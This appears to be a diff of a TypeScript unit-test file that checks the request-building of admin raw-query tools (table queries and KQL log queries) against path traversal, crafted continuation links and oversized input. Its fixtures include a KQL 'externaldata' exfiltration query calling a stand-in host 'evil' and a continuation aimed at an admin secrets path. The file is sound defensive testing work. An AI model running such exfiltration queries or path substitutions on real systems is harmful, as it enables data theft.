@@ -1,5 +1,5 @@
 /**
- * Adversarial UNIT tests for the Global-Admin raw tools (query_table, query_backend_logs).
+ * Adversarial UNIT tests for the Global-Admin raw operations (query_table, query_logs(source="telemetry")).
  *
  * The existing tools-raw.test.ts is a live-backend integration suite gated behind
  * `describe.skipIf(!AUTOPILOT_API_TOKEN)` — so in CI (no token) it goes green without
@@ -7,34 +7,29 @@
  * they ALWAYS run in CI and prove the request the tool *builds* is safe:
  *
  *   - `tableName` is encodeURIComponent'd → path-traversal is contained to one path segment.
- *   - `continuation` cross-tool path substitution is rejected by followNextLink's base-path guard.
+ *   - `continuation` cross-tool path substitution is rejected by followNextLink's base-path guard,
+ *     and query_table without a tableName (the table list) refuses a continuation outright.
  *   - operator-supplied OData `filter` / KQL `query` are forwarded VERBATIM (documenting the
  *     trust boundary: sanitization + RBAC live on the backend, GlobalAdmin-only). These tests
  *     pin that forwarding so a regression that silently mangles or drops the payload is caught,
  *     and so the "no client-side length cap" behavior is explicit rather than accidental.
  *
- * Harness mirrors tools-delegated.test.ts: build a server for a strict-GA caller, pull the raw
- * registered handler, stub global fetch, invoke inside runWithCaller, inspect url + body.
+ * Harness: the real catalog of a Global Admin (catalog-harness), global fetch stubbed, every
+ * call inside runWithCaller, then the captured url + body are inspected.
  */
 import { describe, it, expect, vi, afterEach } from 'vitest';
-import { McpServer } from '@modelcontextprotocol/server';
-import { registerTools } from '../tools.js';
 import { runWithCaller } from '../client.js';
+import { captureTools, resultText, ROLES, type ToolHandler } from './helpers/catalog-harness.js';
 
-type ToolHandler = (args: Record<string, unknown>, extra: unknown) => Promise<{
-  content?: Array<{ type: string; text?: string }>;
-  isError?: boolean;
-}>;
-
-/** Build a strict-GA server and return a tool's raw handler by name. */
+/** A Global Admin's handler of one tool by name. */
 function gaHandler(name: string): ToolHandler {
-  const server = new McpServer({ name: 'test', version: '0.0.0' });
-  registerTools(server, undefined, undefined, undefined, /*ga*/ true, /*strictGa*/ true, /*delegated*/ false);
-  const registry = (server as unknown as { _registeredTools: Record<string, { handler: ToolHandler }> })._registeredTools;
-  const tool = registry[name];
-  if (!tool) throw new Error(`tool ${name} not registered for strict-GA caller`);
+  const tool = captureTools(ROLES.globalAdmin)[name];
+  if (!tool) throw new Error(`tool ${name} not registered for a Global Admin`);
   return tool.handler;
 }
+
+/** query_logs(source="telemetry") — the KQL proxy. */
+const kql = (args: Record<string, unknown>) => gaHandler('query_logs')({ source: 'telemetry', ...args });
 
 interface Captured { url: string; method: string; body: string | undefined; }
 
@@ -58,12 +53,7 @@ function stubFetchCapture(): { calls: Captured[] } {
   return { calls };
 }
 
-function resultText(r: { content?: Array<{ text?: string }> }): string {
-  return (r.content ?? []).map((c) => c.text ?? '').join('\n');
-}
-
 const GA = { token: 'ga-token', isGlobalAdmin: true } as const;
-const extra = { signal: new AbortController().signal };
 
 afterEach(() => vi.unstubAllGlobals());
 
@@ -81,7 +71,7 @@ describe('query_table — tableName path-traversal is contained by encodeURIComp
     const handler = gaHandler('query_table');
     const { calls } = stubFetchCapture();
 
-    await runWithCaller(GA, () => handler({ tableName }, extra));
+    await runWithCaller(GA, () => handler({ tableName }));
 
     expect(calls).toHaveLength(1);
     const url = calls[0].url;
@@ -109,7 +99,7 @@ describe('query_table — crafted continuation cannot bend the request to anothe
     const handler = gaHandler('query_table');
     const { calls } = stubFetchCapture();
 
-    const res = await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation }, extra));
+    const res = await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation }));
 
     // followNextLink throws on base-path mismatch; toolError turns it into an isError result
     // WITHOUT ever issuing the substituted request.
@@ -123,10 +113,35 @@ describe('query_table — crafted continuation cannot bend the request to anothe
     const { calls } = stubFetchCapture();
     const ownLink = '/api/global/raw/tables/Sessions?pageSize=200&continuation=abc';
 
-    await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation: ownLink }, extra));
+    await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation: ownLink }));
 
     expect(calls).toHaveLength(1);
     expect(calls[0].url).toContain(ownLink);
+  });
+});
+
+// ── query_table without tableName: the table list takes no table arguments ──
+describe('query_table without tableName — lists the tables and follows nothing', () => {
+  it('GETs the table list', async () => {
+    const handler = gaHandler('query_table');
+    const { calls } = stubFetchCapture();
+
+    const res = await runWithCaller(GA, () => handler({}));
+
+    expect(res.isError).toBeFalsy();
+    expect(calls).toHaveLength(1);
+    expect(new URL(calls[0].url, 'https://base.invalid').pathname).toMatch(/\/api\/global\/raw\/tables$/);
+  });
+
+  it('refuses a crafted continuation and filter instead of dropping or following them', async () => {
+    const handler = gaHandler('query_table');
+    const { calls } = stubFetchCapture();
+
+    const res = await runWithCaller(GA, () => handler({ continuation: '/api/admin/secrets', filter: "PartitionKey ne ''" }));
+
+    expect(calls).toHaveLength(0);
+    expect(res.isError).toBe(true);
+    expect(resultText(res)).toContain('need a tableName');
   });
 });
 
@@ -143,7 +158,7 @@ describe('query_table — OData filter forwarded verbatim and URL-safely encoded
     const handler = gaHandler('query_table');
     const { calls } = stubFetchCapture();
 
-    await runWithCaller(GA, () => handler({ tableName: 'Sessions', filter }, extra));
+    await runWithCaller(GA, () => handler({ tableName: 'Sessions', filter }));
 
     expect(calls).toHaveLength(1);
     const parsed = new URL(calls[0].url, 'https://base.invalid');
@@ -158,7 +173,7 @@ describe('query_table — fields projection is forwarded and kept across pages',
     const handler = gaHandler('query_table');
     const { calls } = stubFetchCapture();
 
-    await runWithCaller(GA, () => handler({ tableName: 'Sessions', fields: 'Status,StartedAt' }, extra));
+    await runWithCaller(GA, () => handler({ tableName: 'Sessions', fields: 'Status,StartedAt' }));
 
     expect(calls).toHaveLength(1);
     expect(new URL(calls[0].url, 'https://base.invalid').searchParams.get('fields')).toBe('Status,StartedAt');
@@ -169,7 +184,7 @@ describe('query_table — fields projection is forwarded and kept across pages',
     const { calls } = stubFetchCapture();
     const ownLink = '/api/global/raw/tables/Sessions?pageSize=200&continuation=abc&fields=Status%2CStartedAt';
 
-    await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation: ownLink }, extra));
+    await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation: ownLink }));
 
     expect(calls).toHaveLength(1);
     expect(new URL(calls[0].url, 'https://base.invalid').searchParams.get('fields')).toBe('Status,StartedAt');
@@ -180,14 +195,14 @@ describe('query_table — fields projection is forwarded and kept across pages',
     const { calls } = stubFetchCapture();
     const ownLink = '/api/global/raw/tables/Sessions?pageSize=200&continuation=abc&fields=Status';
 
-    await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation: ownLink, fields: 'DeviceName' }, extra));
+    await runWithCaller(GA, () => handler({ tableName: 'Sessions', continuation: ownLink, fields: 'DeviceName' }));
 
     expect(new URL(calls[0].url, 'https://base.invalid').searchParams.get('fields')).toBe('DeviceName');
   });
 });
 
-// ── query_backend_logs: KQL forwarded verbatim over POST ────────────────────
-describe('query_backend_logs — KQL forwarded verbatim in POST body (backend is the gate)', () => {
+// ── query_logs(source="telemetry"): KQL forwarded verbatim over POST ────────
+describe('query_logs(source="telemetry") — KQL forwarded verbatim in POST body (backend is the gate)', () => {
   const queries: Array<[label: string, query: string]> = [
     ['externaldata exfil attempt', "externaldata(x:string)[@'https://evil/e.csv'] with (format='csv')"],
     ['cross-table join', 'traces | join (requests) on operation_Id'],
@@ -196,18 +211,15 @@ describe('query_backend_logs — KQL forwarded verbatim in POST body (backend is
   ];
 
   it.each(queries)('%s reaches /raw/logs unchanged', async (_label, query) => {
-    const handler = gaHandler('query_backend_logs');
     const { calls } = stubFetchCapture();
 
-    await runWithCaller(GA, () => handler({ query }, extra));
+    await runWithCaller(GA, () => kql({ query }));
 
     expect(calls).toHaveLength(1);
     expect(calls[0].method).toBe('POST');
     expect(calls[0].url).toContain('/api/global/raw/logs');
     const sent = JSON.parse(calls[0].body ?? '{}');
     expect(sent.query).toBe(query);
-    // (The PT1H timespan default is applied by the zod inputSchema at the MCP framework
-    // boundary, not inside the raw handler, so it is asserted separately below.)
   });
 
   // NOTE (hardening gap): there is NO client-side length cap on `query`. This test pins the
@@ -215,24 +227,39 @@ describe('query_backend_logs — KQL forwarded verbatim in POST body (backend is
   // deliberate, tested change rather than a silent one. The real DoS gate is backend RBAC
   // (GlobalAdmin-only) + App Insights query limits.
   it('forwards an oversized KQL string without client-side truncation', async () => {
-    const handler = gaHandler('query_backend_logs');
     const { calls } = stubFetchCapture();
     const huge = 'traces | where message contains "' + 'A'.repeat(100_000) + '" | take 1';
 
-    await runWithCaller(GA, () => handler({ query: huge }, extra));
+    await runWithCaller(GA, () => kql({ query: huge }));
 
     expect(calls).toHaveLength(1);
     const sent = JSON.parse(calls[0].body ?? '{}');
     expect(sent.query.length).toBe(huge.length);
   });
 
-  it('honors an explicit timespan', async () => {
-    const handler = gaHandler('query_backend_logs');
+  it('applies the PT1H window, the backend store and the 30 s budget when they are omitted', async () => {
     const { calls } = stubFetchCapture();
 
-    await runWithCaller(GA, () => handler({ query: 'traces | take 1', timespan: 'P1D' }, extra));
+    await runWithCaller(GA, () => kql({ query: 'traces | take 1' }));
+
+    expect(JSON.parse(calls[0].body ?? '{}')).toEqual({ query: 'traces | take 1', timespan: 'PT1H', source: 'backend', budgetSeconds: 30 });
+  });
+
+  it('honors an explicit timespan', async () => {
+    const { calls } = stubFetchCapture();
+
+    await runWithCaller(GA, () => kql({ query: 'traces | take 1', timespan: 'P1D' }));
 
     const sent = JSON.parse(calls[0].body ?? '{}');
     expect(sent.timespan).toBe('P1D');
+  });
+
+  it('sends store as the backend request\'s source', async () => {
+    // `source` is the tool's discriminator; the backend contract keeps the name for the store.
+    const { calls } = stubFetchCapture();
+
+    await runWithCaller(GA, () => kql({ query: 'pageViews | take 1', store: 'web' }));
+
+    expect(JSON.parse(calls[0].body ?? '{}').source).toBe('web');
   });
 });
